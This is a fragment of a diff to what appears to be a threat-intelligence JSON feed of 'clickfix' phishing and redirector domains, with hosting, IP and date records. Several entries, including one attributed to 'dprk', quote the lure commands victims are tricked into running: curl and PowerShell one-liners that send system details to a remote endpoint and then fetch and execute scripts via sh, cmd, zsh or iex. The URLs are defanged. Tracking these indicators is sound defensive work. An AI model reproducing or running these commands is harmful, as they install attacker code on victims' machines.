+    "curl -sL -d \"id=1e83bd49-46dd-4848-b56d-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fthenextrightmovenow.com%2F&os=Mac%2015&lastVisitAt=2026-11-28T15%3A27%3A25.854Z&lastShellAt=2026-11-28T15%3A27%3A25.854Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=8852ad9e-928a-46ed-9f12-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fthenextrightmovenow.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-28T15%3A02%3A40.612Z\"\" -d \"\"lastShellAt=2026-11-28T15%3A02%3A40.612Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\""
    ],
    "connects_to": [
     "fingerprint-veri.info"
    ],
    "lure_from": [
-    "img-codes-cloude.info",
     "api.ipquery.io",
     "tdssecure.beer",
+    "img-codes-cloude.info",
     "codes-veri.beer"
    ]
   },
@@ -311151,7 +310190,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-10-26",
-   "last_seen": "2026-11-27",
+   "last_seen": "2026-11-28",
    "last_online": "2026-11-28",
    "offline_since": null,
    "url": "https://tothgeorgina.hu/",
@@ -311169,7 +310208,7 @@
      "asn": "AS42864",
      "org": "GigaNet-HU Giganet Internet Szolgaltato Kft, HU",
      "first_seen": "2026-10-26",
-     "last_seen": "2026-11-27"
+     "last_seen": "2026-11-28"
     }
    ],
    "hosts": [
@@ -311177,7 +310216,7 @@
      "host": "tothgeorgina.hu",
      "status": "online",
      "first_seen": "2026-10-26",
-     "last_seen": "2026-11-27"
+     "last_seen": "2026-11-28"
     }
    ],
    "actor": null,
@@ -311801,7 +310840,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-10-31",
-   "last_seen": "2026-11-27",
+   "last_seen": "2026-11-28",
    "last_online": "2026-11-28",
    "offline_since": null,
    "url": "https://toyslot.co/",
@@ -311819,7 +310858,7 @@
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-15",
-     "last_seen": "2026-11-27"
+     "last_seen": "2026-11-28"
     },
     {
      "ip": "188.114.97.3",
@@ -311848,7 +310887,7 @@
      "host": "toyslot.co",
      "status": "online",
      "first_seen": "2026-10-31",
-     "last_seen": "2026-11-27"
+     "last_seen": "2026-11-28"
     }
    ],
    "actor": null,
@@ -312371,13 +311410,13 @@
     "ubbrobccheck20.cc"
    ],
    "lure_from": [
+    "tthcsslread21.cc",
+    "tlschssl22read.cc",
     "verifyidentrob01.cc",
     "govrobczxc.cc",
     "fudcomcheck.art",
     "webrtwtre22.cc",
     "webffoo002.cc",
-    "tthcsslread21.cc",
-    "tlschssl22read.cc",
     "fcdnbovres.cc"
    ]
   },
@@ -316254,56 +315293,6 @@
    "lure_from": []
   },
   {
-   "indicator": "tureliceylan.com",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-10-21",
-   "last_seen": "2026-10-21",
-   "last_online": "2026-11-28",
-   "offline_since": null,
-   "url": "https://tureliceylan.com/",
-   "brand": null,
-   "product": null,
-   "hosting": "Hostinger",
-   "dns": "dns-parking.com",
-   "ip": "46.202.158.187",
-   "asn": "AS47583",
-   "org": "AS-HOSTINGER Hostinger International Limited, CY",
-   "country": "DE",
-   "ips": [
-    {
-     "ip": "46.202.158.187",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-10-21",
-     "last_seen": "2026-10-21"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "tureliceylan.com",
-     "status": "online",
-     "first_seen": "2026-10-21",
-     "last_seen": "2026-10-21"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "(irm 'hxxps[:]//t-trustrest[.]com/govnologi/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'} -TimeoutSec 45)|iex"
-   ],
-   "connects_to": [
-    "t-trustrest.com"
-   ],
-   "lure_from": [
-    "interseq.at"
-   ]
-  },
-  {
    "indicator": "turgutludahaliyikama.com",
    "type": "domain",
    "category": "clickfix",
@@ -318448,15 +317437,16 @@
    "actor": "dprk",
    "actor_link": "linked",
    "commands": [
-    "curl -sL -d \"id=45e571df-9436-46f5-9f18-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fuktopthesis.co.uk%2F&os=Mac%2015&lastVisitAt=2026-11-22T14%3A59%3A25.604Z&lastShellAt=2026-11-22T14%3A59%3A25.604Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=a82167c4-7b28-4182-8e23-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fuktopthesis.co.uk%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-22T14%3A54%3A58.856Z\"\" -d \"\"lastShellAt=2026-11-22T14%3A54%3A58.856Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
+    "curl -sL -d \"id=6a5d1be7-0458-4979-a6fa-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fuktopthesis.co.uk%2F&os=Mac%2015&lastVisitAt=2026-11-28T15%3A57%3A19.281Z&lastShellAt=2026-11-28T15%3A57%3A19.281Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=fe63144c-c8fa-425e-8afa-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fuktopthesis.co.uk%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-28T15%3A50%3A41.535Z\"\" -d \"\"lastShellAt=2026-11-28T15%3A50%3A41.535Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
    ],
    "connects_to": [
     "fingerprint-veri.info"
    ],
    "lure_from": [
-    "img-codes-cloude.info"
+    "img-codes-cloude.info",
+    "codes-veri.beer"
    ]
   },
   {
@@ -328680,7 +327670,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-11-02",
-   "last_seen": "2026-11-27",
+   "last_seen": "2026-11-28",
    "last_online": "2026-11-28",
    "offline_since": null,
    "url": "https://vlrsolar.com.br/",
@@ -328698,7 +327688,7 @@
      "asn": "AS47583",
      "org": "AS-HOSTINGER Hostinger International Limited, CY",
      "first_seen": "2026-11-15",
-     "last_seen": "2026-11-27"
+     "last_seen": "2026-11-28"
     },
     {
      "ip": "2a02:4780:45:f2bb:aacb:dda0:c0cc:15e9",
@@ -328734,7 +327724,7 @@
      "host": "vlrsolar.com.br",
      "status": "online",
      "first_seen": "2026-11-02",
-     "last_seen": "2026-11-27"
+     "last_seen": "2026-11-28"
     }
    ],
    "actor": null,
@@ -331076,13 +330066,13 @@
    ],
    "lure_from": [
     "fudcomcheck.art",
+    "tthcsslread21.cc",
+    "tlschssl22read.cc",
     "fcdnbovres.cc",
     "webrtwtre22.cc",
     "webffoo002.cc",
     "ubbrobccheck20.cc",
-    "govrobczxc.cc",
-    "tthcsslread21.cc",
-    "tlschssl22read.cc"
+    "govrobczxc.cc"
    ]
   },
   {
@@ -337366,7 +336356,7 @@
    "role": "Redirector",
    "status": "online",
    "first_seen": "2026-10-23",
-   "last_seen": "2026-11-27",
+   "last_seen": "2026-11-28",
    "last_online": "2026-11-28",
    "offline_since": null,
    "url": "https://x666gamee.com.pk/",
@@ -337384,7 +336374,7 @@
      "asn": "AS22612",
      "org": "NAMECHEAP-NET - Namecheap, Inc., US",
      "first_seen": "2026-10-23",
-     "last_seen": "2026-11-27"
+     "last_seen": "2026-11-28"
     }
    ],
    "hosts": [
@@ -337392,7 +336382,7 @@
      "host": "x666gamee.com.pk",
      "status": "online",
      "first_seen": "2026-10-23",
-     "last_seen": "2026-11-27"
+     "last_seen": "2026-11-28"
     }
    ],
    "actor": null,
@@ -337449,62 +336439,6 @@
    ],
    "connects_to": [],
    "lure_from": []
-  },
-  {
-   "indicator": "xdevelopers.in",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-11-01",
-   "last_seen": "2026-11-01",
-   "last_online": "2026-11-28",
-   "offline_since": null,
-   "url": "https://xdevelopers.in/",
-   "brand": null,
-   "product": null,
-   "hosting": "Hostinger",
-   "dns": "dns-parking.com",
-   "ip": "92.113.16.121",
-   "asn": "AS47583",
-   "org": "AS-HOSTINGER Hostinger International Limited, CY",
-   "country": "DE",
-   "ips": [
-    {
-     "ip": "92.113.16.121",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-01",
-     "last_seen": "2026-11-01"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "xdevelopers.in",
-     "status": "online",
-     "first_seen": "2026-11-01",
-     "last_seen": "2026-11-01"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "curl -s $(echo \"[encoded]\" | openssl base64 -d -A) | zsh",
-    "(irm 'hxxps[:]//github[.]pw/8pchkbdes5/[id]')|iex",
-    "(irm 'hxxps[:]//t-trustresnew[.]com/ae8ouxb9gx/[id]')|iex"
-   ],
-   "connects_to": [
-    "trek-72.com",
-    "github.pw",
-    "t-trustresnew.com",
-    "trustchecknes.com",
-    "t-trustrest.com"
-   ],
-   "lure_from": [
-    "interseq.at"
-   ]
   },
   {
    "indicator": "xelorkesselhaus.de",
